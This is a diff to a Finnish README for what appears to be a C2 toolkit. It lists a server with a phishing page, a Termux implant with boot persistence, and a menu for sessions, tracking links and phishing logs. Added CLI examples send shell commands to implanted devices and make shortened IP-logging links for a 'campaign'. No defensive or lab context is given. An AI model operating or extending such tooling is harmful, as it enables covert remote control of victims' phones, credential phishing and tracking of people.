@@ -16,6 +16,8 @@ kuuntele mitään. Palvelin ei koskaan yhdistä implanttiin.
 
 | Tiedosto | Tehtävä |
 | --- | --- |
+| `run.sh` | Yksi tiedosto: venv, riippuvuudet, avaimet, valikko |
+| `tmx.py` | Valikko ja komentorivi samoihin toimintoihin |
 | `c2_server.py` | API, selainkonsoli, SQLite, tiedostonsiirto, phish-sivu |
 | `implant.py` | Agentti: pelkkä stdlib, toimii Termuxin pythonilla ilman pip:iä |
 | `termux/install.sh` | Asennus Termuxiin (python, wake-lock, boot-skripti) |
@@ -23,7 +25,40 @@ kuuntele mitään. Palvelin ei koskaan yhdistä implanttiin.
 | `tmx.db`, `received/` | Syntyvät ajossa, eivät versioinnissa |
 | `Korjaa.py` | Alkuperäinen yksitiedostoversio, säilytetty sellaisenaan; ei ylläpidossa |
 
-## Palvelin
+## Yksi tiedosto
+
+```bash
+bash run.sh
+```
+
+Skripti luo `.venv`in jos sitä ei ole, asentaa `aiohttp`in, generoi
+operaattori- ja bootstrap-avaimen ja avaa valikon:
+
+```
+ 1  käynnistä palvelin              6  seurantalinkki (IP-osuma)
+ 2  käynnistä implantti             7  osumaloki
+ 3  istunnot                        8  kalastusloki
+ 4  lähetä komento                  9  tiedostot
+ 5  seuraa istuntoa                 0  lopeta
+```
+
+Samat toiminnot suoraan:
+
+```bash
+export TMX_TOKEN=<operaattoritoken>
+.venv/bin/python tmx.py sessions
+.venv/bin/python tmx.py send --session <id> --kind shell --arg 'id'
+.venv/bin/python tmx.py follow --session <id>
+.venv/bin/python tmx.py link --label kampanja --shorten
+.venv/bin/python tmx.py hits
+```
+
+`TMX_C2`, `TMX_PHISH`, `TMX_TOKEN`, `TMX_BOOTSTRAP` ja `TMX_SHORTENER`
+ympäristömuuttujat ohjaavat osoitteet ja avaimet. Lyhennin ohitetaan
+automaattisesti, jos osoite on paikallinen — lyhennyspalvelut eivät hyväksy
+`127.0.0.1`-linkkejä.
+
+## Palvelin käsin
 
 ```bash
 python3 -m venv .venv && .venv/bin/pip install -r requirements.txt
